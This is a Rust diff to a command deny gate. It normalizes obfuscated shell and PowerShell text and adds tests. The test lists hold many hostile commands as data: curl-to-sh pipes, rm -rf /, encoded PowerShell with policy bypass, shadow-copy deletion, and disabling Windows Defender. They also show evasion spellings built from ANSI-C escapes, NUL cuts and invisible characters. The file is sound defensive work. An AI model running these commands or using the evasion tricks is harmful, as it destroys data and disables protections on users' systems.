+pub const ESCAPED_REASON: &str = "types text spelled in escape codes";
+
+/// Python `READINGS_SEP`: [`normalize_for_deny`] joins its readings with
+/// it. A line break ends each command and the `;` keeps `\s` in a rule from
+/// spanning two readings.
+pub const READINGS_SEP: &str = "\n;\n";
+
 /// Undo shell obfuscation for the deny check only; the typed text is unchanged.
 pub fn normalize_for_deny(text: &str) -> String {
     let n = normalizer();
@@ -160,37 +980,55 @@ pub fn normalize_for_deny(text: &str) -> String {
     // A backslash before a line break continues the command on the next line.
     let out = n.continuation.replace_all(&out, " ");
     // Quotes inside or around a bare word vanish in the shell: ba''sh,
-    // b"a"sh, 'sh' and $'curl' run bash, sh and curl. Inside $'...' the
-    // shell decodes \xHH and \NNN: $'\x73h' and $'\163h' run sh; an
-    // escape that decodes to anything else is "_".
-    let out = n.ansi_c.replace_all(&out, |c: &Captures| {
-        let body = n
-            .ansi_c_escape
-            .replace_all(&c[1], |e: &Captures| {
-                let code = match e.get(1) {
-                    Some(hex) => u32::from_str_radix(hex.as_str(), 16),
-                    None => u32::from_str_radix(&e[2], 8),
-                };
-                // At most 0o777: always a valid char. Anything but a word
-                // character, ".", "/" or "-" ($'\x0a', $'\x3b') is "_", as
-                // bash keeps it inside the word.
-                match code.ok().and_then(char::from_u32).map(String::from) {
-                    Some(ch) if ch == "\0" || n.ansi_c_keep.is_match(&ch) => ch,
-                    _ => "_".to_string(),
-                }
-            })
-            .into_owned();
-        // Bash cuts a $'...' string at a NUL and drops the rest of it:
-        // sudo$'\x00' ls runs sudo ls (Python: _ansi_c_body).
-        match body.find('\0') {
-            Some(i) => body[..i].to_string(),
-            None => body,
+    // b"a"sh, 'sh' and $'curl' run bash, sh and curl. $'...' is read as bash
+    // reads it (ansi_c_reading): $'\x73h', $'sh' and $'\563h' run sh,
+    // and a NUL drops the rest of that string. Each way of reading it
+    // (following bash's quoting or not, with the NUL cut or not) is checked:
+    // the result joins the distinct readings, so another reading can only
+    // add a deny.
+    // main's reading before #340 (ansi_c_strings_v1) comes first and as it
+    // was, so this is never laxer than main.
+    let mut readings: Vec<String> = vec![ansi_c_strings_v1(&out)];
+    // #340's reading of case, esac and $(( (legacy) is checked too, so the
+    // newer reading can only add a deny.
+    for (quotes, cut, legacy) in [
+        (true, true, false),
+        (true, false, false),
+        (true, true, true),
+        (true, false, true),
+        (false, true, false),
+        (false, false, false),
+    ] {
+        let r = ansi_c_reading(&out, quotes, cut, legacy);
+        if !readings.contains(&r) {
+            readings.push(r);
         }
-    });
+    }
+    let mut done: Vec<String> = vec![];
+    for r in readings {
+        let r = n.quoted.replace_all(&r, |c: &Captures| {
+            c.get(1).or_else(|| c.get(2)).map_or("", |m| m.as_str()).to_string()
+        });
+        // The shell drops a backslash before a letter or digit: s\udo runs sudo.
+        let r = n.escape.replace_all(&r, "${1}").into_owned();
+        if !done.contains(&r) {
+            done.push(r);
+        }
+    }
+    done.join(READINGS_SEP)
+}
+
+/// Python `normalize_for_deny_v1`: [`normalize_for_deny`] as main had it
+/// before #340, with only main's `$'...'` reading; a test checks the gate
+/// never denies less than this.
+pub fn normalize_for_deny_v1(text: &str) -> String {
+    let n = normalizer();
+    let out = n.ifs.replace_all(text, " ");
+    let out = n.continuation.replace_all(&out, " ");
+    let out = ansi_c_strings_v1(&out);
     let out = n.quoted.replace_all(&out, |c: &Captures| {
         c.get(1).or_else(|| c.get(2)).map_or("", |m| m.as_str()).to_string()
     });
-    // The shell drops a backslash before a letter or digit: s\udo runs sudo.
     n.escape.replace_all(&out, "${1}").into_owned()
 }
 
@@ -227,7 +1065,201 @@ mod tests {
         assert!(deny_text(&normalize_for_deny("curl${IFS}x|sh")));
         assert!(windows_deny_text("del C:\\x"));
         assert!(windows_deny_text("powershell -NoProfile -enc AAAA "));
+        assert!(windows_deny_text(
+            "powershell -NoProfile -ExecutionPolicy Bypass -enc AAAA"
+        ));
+        assert!(!windows_deny_text(
+            "powershell -ExecutionPolicy Bypass -File a.ps1 -e b"
+        ));
         assert!(!windows_deny_text("please format the report"));
+    }
+
+    /// Windows deny variants, round two: switches before the program in
+    /// Start-Process and cmd's start, a quoted path with spaces, -enc:x and
+    /// -"enc"; Defender changes that ask; prose with "start" passes.
+    #[test]
+    fn start_after_at_assignment_cmd_keywords_and_marks_inside_a_word_is_denied() {
+        for t in [
+            "@start shutdown /s /t 0",
+            "$p = Start-Process powershell -enc X",
+            "$null = saps powershell -ArgumentList '-enc','X'",
+            "for /l %i in (1,1,1) do start shutdown /s",
+            "if exist C:\\x start taskkill /f /im explorer.exe",
+            "call start diskpart",
+            "... else start vssadmin delete shadows /all",
+            "c\u{ad}all start diskpart",
+            "... e\u{301}lse start vssadmin delete shadows /all",
+            "Set-MpPreference -demsc $true",
+        ] {
+            assert!(windows_deny_text(t), "{t}");
+            assert!(
+                windows_deny_v1(t) || t.contains("-demsc") || t.contains('\u{301}'),
+                "main: {t}"
+            );
+        }
+        for t in ["Please start rm work on the branch", "Set-MpPreference -Debug"] {
+            assert!(!windows_deny_text(t), "{t}");
+        }
+        assert!(windows_asks("Set-Mp\u{200d}Preference -MAPSReporting 0"));
+        // Inline code in prose is not an interpreter fetch.
+        for t in [
+            "Make sure `python3` and curl are installed",
+            "Install `node`, then wget it",
+        ] {
+            assert!(!deny_text(&normalize_for_deny(t)), "{t}");
+        }
+        assert!(deny_text(&normalize_for_deny("python3 <<< \"$(curl x)\"")));
+    }
+
+    #[test]
+    fn windows_deny_variants_round_two() {
+        for t in [
+            "Start-Process -Verb RunAs powershell -ArgumentList '-enc SQBFAFgA'",
+            "Start-Process -FilePath powershell -ArgumentList '-enc SQBFAFgA'",
+            "Start-Process -WindowStyle Hidden powershell -enc SQBFAFgA",
+            "start /b powershell -enc SQBFAFgA",
+            "start /min powershell -ec SQBFAFgA",
+            "cmd /c start /b powershell -enc SQBFAFgA",
+            "start \"x\" /b powershell -enc SQBFAFgA",
+            "\"C:\\Program Files\\PowerShell\\7\\pwsh.exe\" -enc SQBFAFgA",
+            "& \"C:\\Program Files\\PowerShell\\7\\pwsh.exe\" -NoProfile -enc SQBFAFgA",
+            "powershell -enc:SQBFAFgA",
+            "powershell -EncodedCommand:SQBFAFgA",
+            "powershell -e:SQBFAFgA",
+            "powershell -\"enc\" SQBFAFgA",
+            "powershell -'ec' SQBFAFgA",
+            "Set-MpPreference -DisableRealtimeMonitoring $true",
+            "Set-MpPreference -DisableRealtimeMonitoring",
+            "Set-MpPreference -DisableRealtimeMonitoring:$true",
+            "Set-MpPreference -DisableIOAVProtection 1 -Force",
+            "Set-MpPreference -drtm $true",
+            "Set-MpPreference -DisableBehaviorMonitoring -DisableIOAVProtection $false",
+            "Set-MpPreference \u{2013}DisableRealtimeMonitoring $true",
+            "Add-MpPreference -ExclusionPath C:\\x",
+            "Set-MpPreference -ExclusionProcess x.exe",
+            "start del C:\\x",
+            "x; start rd /s /q C:\\x",
+            // Invisible marks before the command.
+            "\u{200d}del C:\\x",
+            "\u{ad}start del C:\\x",
+            "\u{301}powershell -enc SQBFAFgA",
+            "x; \u{200b}Start-Process powershell -ArgumentList '-enc SQBFAFgA'",
+        ] {
+            assert!(windows_deny_text(t), "{t}");
+        }
+        for t in [
+            "Set-MpPreference -MAPSReporting 0",
+            "Set-MpPreference -PUAProtection 0",
+            "Set-MpPreference -PUAProtection Disabled",
+            "Set-MpPreference -EnableControlledFolderAccess Disabled",
+            "Set-MpPreference -SubmitSamplesConsent NeverSend",
+            "Set-MpPreference -HighThreatDefaultAction Allow",
+            "Set-MpPreference -SevereThreatDefaultAction 6",
+            "Add-MpPreference -AttackSurfaceReductionOnlyExclusions C:\\x",
+            "Add-MpPreference -ControlledFolderAccessAllowedApplications C:\\x.exe",
+            "Set-MpPreference -DisableRealtimeMonitoring $false",
+            "Set-MpPreference -DefinitionUpdatesChannel Broad",
+            "Set-MpPreference -SignatureUpdateInterval 4 -Debug",
+            "reg add \"HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows Defender\" /v DisableAntiSpyware /t REG_DWORD /d 1 /f",
+            "Set-ItemProperty -Path \"HKLM:\\SOFTWARE\\Policies\\Microsoft\\Windows Defender\" -Name DisableAntiSpyware -Value 1",
+            "New-ItemProperty -Path \"HKLM:\\SOFTWARE\\Microsoft\\Windows Defender\\Features\" -Name TamperProtection -Value 0",
+            "Invoke-CimMethod -Namespace root/Microsoft/Windows/Defender -ClassName MSFT_MpPreference -MethodName Set",
+            "wmic /namespace:\\\\root\\Microsoft\\Windows\\Defender path MSFT_MpPreference call Set",
+            "sc stop WinDefend",
+            "sc config WinDefend start= disabled",
+            "Stop-Service WinDefend",
+            "Set-Service -Name WinDefend -StartupType Disabled",
+            "net stop WinDefend",
+        ] {
+            assert!(windows_asks(t) && !windows_deny_text(t), "{t}");
+        }
+        for t in [
+            "Please start rm work on the branch",
+            "I will start del work tomorrow",
+            "Get-MpPreference",
+            "Get-Service WinDefend",
+            "Remove-MpPreference -ExclusionPath C:\\x",
+            "start chrome https://example.com",
+            "Start-Process notepad",
+            "powershell -File build.ps1 -e prod",
+            "reg add HKCU\\Software\\Acme /v x /d 1",
+            "sc query WinDefend",
+        ] {
+            assert!(!windows_deny_text(t) && !windows_asks(t), "{t}");
+        }
+    }
+
+    /// Windows deny variants: encoded PowerShell in any spelling, cmd or
+    /// PowerShell started through Start-Process, and Defender turned off.
+    #[test]
+    fn windows_deny_variants() {
+        for t in [
+            "powershell -enc SQBFAFgA",
+            "powershell -NoProfile -enc SQBFAFgA",
+            "powershell -ExecutionPolicy Bypass -enc SQBFAFgA",
+            "powershell.exe -NoProfile -ExecutionPolicy Bypass -EncodedCommand SQBFAFgA",
+            "powershell -w hidden -nop -ep bypass -e SQBFAFgA",
+            "pwsh -WindowStyle 'Hidden' -NonInteractive -enc SQBFAFgA",
+            "powershell -Version \"5.1\" -enc SQBFAFgA",
+            "powershell -ExecutionPolicy:Bypass -enc SQBFAFgA",
+            "powershell -ec SQBFAFgA",
+            "powershell -encod SQBFAFgA",
+            "powershell -ep bypass /enc SQBFAFgA",
+            "cmd /c powershell -ep bypass -enc SQBFAFgA",
+            "powershell -EncodedC SQBFAFgA",
+            "powershell -en SQBFAFgA",
+            "powershell -enco SQBFAFgA",
+            "powershell /ec SQBFAFgA",
+            "powershell \u{2013}enc SQBFAFgA",
+            "powershell -NoProfile \u{2014}EncodedCommand SQBFAFgA",
+            "pwsh.exe -NonInteractive -EncodedCommand SQBFAFgA",
+            "Start-Process powershell -ArgumentList '-enc SQBFAFgA'",
+            "Start-Process powershell -WindowStyle Hidden -ArgumentList '-ec SQBFAFgA'",
+            "start powershell -e SQBFAFgA",
+            "saps pwsh '-EncodedCommand','SQBFAFgA'",
+            "Start-Process cmd -ArgumentList '/c del /s /q C:\\x'",
+            "Start-Process cmd '/c rd /s /q C:\\x'",
+            "Start-Process cmd.exe \"/c del C:\\x\"",
+            "Start-Process -FilePath cmd -ArgumentList '/c del C:\\x'",
+            "Start-Process cmd -Verb RunAs -ArgumentList '/c del C:\\x'",
+            "saps cmd -ArgumentList '/k format c: /q'",
+            "Start-Process cmd -ArgumentList '/c vssadmin delete shadows /all'",
+            "Start-Process powershell -ArgumentList '-c Remove-Item -Recurse C:\\x'",
+            "Start-Process powershell -ArgumentList '-NoProfile -Command Remove-Item C:\\x'",
+            "Start-Process pwsh -ArgumentList '-ep bypass -c Remove-Item C:\\x'",
+            "saps powershell @('-c', 'Remove-Item C:\\x')",
+            "Set-MpPreference -DisableRealtimeMonitoring $true",
+            "Set-MpPreference -DisableIOAVProtection $true -DisableBehaviorMonitoring $true",
+            "Set-MpPreference -drtm $true",
+            "Set-MpPreference -ExclusionPath C:\\x",
+            "Add-MpPreference -ExclusionPath C:\\Users",
+            "Add-MpPreference -ExclusionProcess x.exe",
+            "powershell -c Set-MpPreference -DisableRealtimeMonitoring 1",
+            "Set-MpPreference \u{2013}DisableRealtimeMonitoring $true",
+            "x; Add-MpPreference -ExclusionExtension .exe",
+        ] {
+            assert!(windows_deny_text(t), "{t}");
+        }
+        for t in [
+            "powershell -ExecutionPolicy Bypass -File build.ps1",
+            "powershell -ExecutionPolicy Bypass -File build.ps1 -e prod",
+            "powershell -NoProfile build.ps1 -e prod",
+            "pwsh -NoProfile -Command Get-Content x.txt -Encoding utf8",
+            "powershell -ep bypass -Command Out-File x.txt -enc utf8",
+            "powershell -Version 5.1 -NoExit",
+            "the powershell -ExecutionPolicy switch",
+            "Get-MpPreference",
+            "Set-MpPreference -SignatureUpdateInterval 4",
+            "Remove-MpPreference -ExclusionPath C:\\x",
+            "Start-Process notepad",
+            "Start-Process cmd",
+            "Start-Process powershell -ArgumentList '-NoProfile -File build.ps1'",
+            "Start-Process cmd -ArgumentList '/c dir'",
+            "start chrome https://example.com",
+            "Start-Process pwsh -ArgumentList '-File build.ps1 -e prod'",
+        ] {
+            assert!(!windows_deny_text(t), "{t}");
+        }
     }
 
     /// `unit` repeated to exactly 2,000 characters, the `type` cap
@@ -504,6 +1536,227 @@ mod tests {
     }
 
     #[test]
+    fn the_ansi_c_scanner_reads_strings_as_bash_does() {
+        for t in [
+            "su$'\\0 x'do ls",
+            "su$'\\0;'do ls",
+            "r$'\\0 -rf'm -rf /",
+            "su$'\\x00|'do ls",
+            "su$'\\0 && rm'do ls",
+            "mk$'\\0 x'fs /dev/disk2",
+            "curl x | b$'\\0 ;'ash",
+            "curl x | sh$'\\0 |x'",
+            "e$'\\0 ;'val \"$(curl x)\"",
+            "$'\\0 x'sudo ls",
+            "sudo$'\\0\\'x' ls",
+            "$'\\563'udo ls",
+            "su$'\\400'do ls",
+            "$'\\562'm -rf /",
+            "sudo$'\\400' ls",
+            "curl x | $'\\563'h",
+            "$'\\555'kfs /dev/disk2",
+            "su$'\\c@'do ls",
+            "su$'\\c`'do ls",
+            "su$'\\c 'do ls",
+            "sudo$'\\c@' ls",
+            "r$'\\c@x'm -rf /",
+            "curl x | sh$'\\c@'",
+            "$'\\c@'sudo ls",
+            "$'\\u0073'udo ls",
+            "$'\\u73'udo ls",
+            "$'\\U00000073'udo ls",
+            "$'s'udo ls",
+            "curl x | $'s'h",
+            "curl x | $\"sh\"",
+            "curl x | $\"bash\"",
+            "curl x | $'\\u0073\\u0068'",
+            "su$'\\u0'do ls",
+            "printf '%s$' \\0; sudo ls; echo 'done'",
+            "grep 'a$' f \\0; curl x | sh; echo 'y'",
+            "grep 'x$' f; $'\\x72'm -rf /",
+            "echo \"$'\"\\0; sudo ls; echo \"'\"",
+            "echo \\$'\\0\\'; sudo ls #'",
+            "echo $$'\\0\\'; sudo ls #'",
+            "curl x $'\\c' | $'\\x73'h",
+            "su$'\\UFFFFFFFF'do ls",
+            "su$'\\U80000000'do ls",
+            "echo \"$(su$'\\0 x'do ls)\"",
+            "echo \"$($'\\x73'udo ls)\"",
+            "curl x $'\\c\\\\' | $'\\x73'h",
+            "curl x $'\\c\\'' | $'\\x73'h",
+            "echo a #$'\\0' x\nsudo ls",
+            "printf %s '$'\\0 ;r$'\\x6d' -rf /",
+        ] {
+            assert!(deny_text(&normalize_for_deny(t)), "{t}");
+        }
+        for (text, read) in [
+            ("su$'\\0 x'do ls", "sudo ls"),
+            ("$'\\563'udo", "sudo"),
+            ("su$'\\400'do", "sudo"),
+            ("su$'\\c@'do", "sudo"),
+            ("$'\\cA'", "_"),
+            ("$'\\u0073\\U00000068'", "sh"),
+            ("$'\\U00110000'", "_"),
+            ("$'\\uD800'", "_"),
+            ("$'\\x'", "\\x"),
+            ("$'\\z'", "\\z"),
+            ("$'a b;c'", "a b;c"),
+            ("$'\\''", "_"),
+            ("$'\\n\\t'", "__"),
+            ("$\"sh\"", "\"sh\""),
+            ("echo $'open", "echo $'open"),
+            ("$'\\0'$'s'", "s"),
+            ("$'\\c\\u0041'", "_u0041"),
+            ("${x:-\"}\"} su$''do", "${x:-\"}\"} sudo"),
+            ("${x:-'}'} su$''do", "${x:-'}'} sudo"),
+            ("\"${x:-'}'}\" su$''do", "\"${x:-'}'}\" sudo"),
+            ("\"$( (a) ; su$''do )\"", "\"$( (a) ; sudo )\""),
+            ("cat <<'E'\n$($'\\x73')\nE", "cat <<'E'\n$($'\\x73')\nE"),
+            ("cat <<-E\n\tx\n\tE\n$'\\x73'", "cat <<-E\n\tx\n\tE\ns"),
+            ("echo `echo $'`; su$''do ls", "echo `echo $'`; sudo ls"),
+            (
+                "\"$(case x in x) su$''do ls;; esac)\"",
+                "\"$(case x in x) sudo ls;; esac)\"",
+            ),
+            ("\"${x:-{}\"; su$''do ls", "\"${x:-{}\"; sudo ls"),
+            ("a\u{b}#$'\\x73'", "a\u{b}#s"),
+            ("echo $((1<<2))\n$'\\x73'", "echo $((1<<2))\ns"),
+            ("((x<<2))\n$'\\x73'", "((x<<2))\ns"),
+            ("su$'\\c'do", "su\\cdo"),
+            ("su$'\\c\\\\'do", "su_do"),
+            ("su$'\\c\\\\x'do", "su_xdo"),
+            ("su$'\\c\\''do", "su_'do"),
+            ("su$'\\UFFFFFFFF'do", "sudo"),
+            ("su$'\\U80000000'do", "sudo"),
+            ("su$'\\U7FFFFFFF'do", "su_do"),
+            ("'a$'$'\\x73'", "'a$'s"),
+            ("x$$'\\x73'", "x$$'\\x73'"),
+            ("\\$'\\x73'", "\\$'\\x73'"),
+            ("a #$'\\x73'", "a #$'\\x73'"),
+            ("a#$'\\x73'", "a#s"),
+            ("\"a\\\"$'\"$'\\x73'", "\"a\\\"$'\"s"),
+            (
+                "\"$(case x in a) :;; esac)\" $'\\x41'",
+                "\"$(case x in a) :;; esac)\" A",
+            ),
+            ("\"$(echo case x)\" $'\\x41'", "\"$(echo case x)\" A"),
+            (
+                "\"$(case x in x) echo esac;; y) :;; esac; echo $'\\x41')\"",
+                "\"$(case x in x) echo esac;; y) :;; esac; echo A)\"",
+            ),
+            (
+                "\"$(if :; then case x in x) :;; esac; fi; echo $'\\x41')\"",
+                "\"$(if :; then case x in x) :;; esac; fi; echo A)\"",
+            ),
+            ("$(( $'\\x31' + 1 ))", "$(( 1 + 1 ))"),
+            ("\"$(( (1) + $'\\x31' ))\"", "\"$(( (1) + 1 ))\""),
+            ("\"$((echo x); $'\\x41')\"", "\"$((echo x); A)\""),
+            ("\"$( ((echo x) ); $'\\x41')\"", "\"$( ((echo x) ); A)\""),
+            ("`echo x` $'\\x41'", "`echo x` A"),
+            (
+                "\"$(case x in x) case y in y) :;; esac;; z) :;; esac; echo $'\\x41')\"",
+                "\"$(case x in x) case y in y) :;; esac;; z) :;; esac; echo A)\"",
+            ),
+            (
+                "\"$(case x in x) if :; then :; fi esac)\" $'\\x41'",
+                "\"$(case x in x) if :; then :; fi esac)\" A",
+            ),
+            (
+                "\"$(case x in x) for i in 1; do :; done esac)\" $'\\x41'",
+                "\"$(case x in x) for i in 1; do :; done esac)\" A",
+            ),
+            (
+                "\"$(case x in x) { :; } esac)\" $'\\x41'",
+                "\"$(case x in x) { :; } esac)\" A",
+            ),
+            (
+                "\"$(case x in x) [[ x ]] esac)\" $'\\x41'",
+                "\"$(case x in x) [[ x ]] esac)\" A",
+            ),
+            (
+                "\"$(case x in x) case y in y) :;; esac esac)\" $'\\x41'",
+                "\"$(case x in x) case y in y) :;; esac esac)\" A",
+            ),
+            ("\"$(case x in esac)\" $'\\x41'", "\"$(case x in esac)\" A"),
+            (
+                "\"$(case x in x) :;; case | y) :;; esac)\" $'\\x41'",
+                "\"$(case x in x) :;; case | y) :;; esac)\" A",
+            ),
+            (
+                "\"$(function f case x in x) :;; esac; echo $'\\x41')\"",
+                "\"$(function f case x in x) :;; esac; echo A)\"",
+            ),
+            (
+                "\"$(time -p case x in x) :;; esac; echo $'\\x41')\"",
+                "\"$(time -p case x in x) :;; esac; echo A)\"",
+            ),
+            (
+                "\"$(coproc case x in x) :;; esac; echo $'\\x41')\"",
+                "\"$(coproc case x in x) :;; esac; echo A)\"",
+            ),
+            ("$(( 1 #\"(\" + $'\\x31' ))", "$(( 1 #\"(\" + 1 ))"),
+            ("$(( 1 #\\( + $'\\x31' ))", "$(( 1 #\\( + 1 ))"),
+            ("$(( 1 #'(' + $'\\x31' ))", "$(( 1 #'(' + 1 ))"),
+            ("\"$(( 1 #x + $'\\x31' ))\"", "\"$(( 1 #x + 1 ))\""),
+        ] {
+            assert_eq!(ansi_c_strings(text), read, "{text}");
+        }
+    }
+
+    /// normalize_for_deny also reads case, esac and $(( as #340 did.
+    #[test]
+    fn the_legacy_reading_keeps_340s_case_esac_and_arithmetic() {
+        for (text, read) in [
+            ("\"$(echo case x)\" $'\\x41'", "\"$(echo case x)\" $'\\x41'"),
+            ("\"$((echo x); $'\\x41')\"", "\"$((echo x); $'\\x41')\""),
+            (
+                "\"$(case x in x) :;; esac)\" $'\\x41'",
+                "\"$(case x in x) :;; esac)\" A",
+            ),
+        ] {
+            assert_eq!(ansi_c_reading(text, true, true, true), read, "{text}");
+        }
+    }
+
+    #[test]
+    fn a_decoy_quote_before_case_esac_or_dollar_paren_paren_hides_no_command() {
+        let rows: Vec<(String, String)> = serde_json::from_str(include_str!("../tests/fixtures/decoys.json")).unwrap();
+        assert_eq!(rows.len(), 93);
+        for (text, family) in rows {
+            assert!(deny_text(&normalize_for_deny(&text)), "{family}: {text}");
+        }
+    }
+
+    #[test]
+    fn a_command_spelled_in_escape_codes_asks() {
+        for (text, spells) in [
+            ("$'\\x73'udo", true),
+            ("x $'\\163'", true),
+            ("$'\\u0041'", true),
+            ("$'\\U0000007e'", false),
+            ("'a$' \"$'\\x3b'\"", false),
+            ("$'\\n\\t\\r'", false),
+            ("$'\\x1b[0m'", false),
+            ("$'\\033[1m'", false),
+            ("$'\\0'", false),
+            ("$'\\x20'", false),
+            ("$'\\e[31m'", false),
+            ("$'\\cA'", false),
+            ("echo \\x73", false),
+            ("$'it\\'s'", false),
+            ("$'\\u00e9'", false),
+            ("echo $'It\\x27s done'", false),
+            ("sed $'s/\\x27/\"/g' f", false),
+            ("cut -d $'\\x3a' -f1", false),
+            ("$'\\\\x41'", false),
+            ("$'\\x31'", true),
+            ("$'a$'\\x41'", true),
+        ] {
+            assert_eq!(ansi_c_spells_command(text), spells, "{text}");
+        }
+    }
+
+    #[test]
     fn a_nul_cuts_the_ansi_c_string_as_in_bash() {
         for t in [
             "sudo$'\\0' ls",
@@ -538,8 +1791,10 @@ mod tests {
         ] {
             assert!(deny_text(&normalize_for_deny(t)), "{t}");
         }
-        assert_eq!(normalize_for_deny("sudo$'\\x00' ls"), "sudo ls");
-        assert_eq!(normalize_for_deny("su$'\\0x'do $'\\x41\\0\\x42'"), "sudo A");
+        assert_eq!(ansi_c_strings("sudo$'\\x00' ls"), "sudo ls");
+        assert_eq!(ansi_c_strings("su$'\\0x'do $'\\x41\\0\\x42'"), "sudo A");
+        // The deny check also reads the text without the cut.
+        assert_eq!(normalize_for_deny("sudo$'\\x00' ls"), "sudo ls\n;\nsudo_ ls");
     }
 
     #[test]
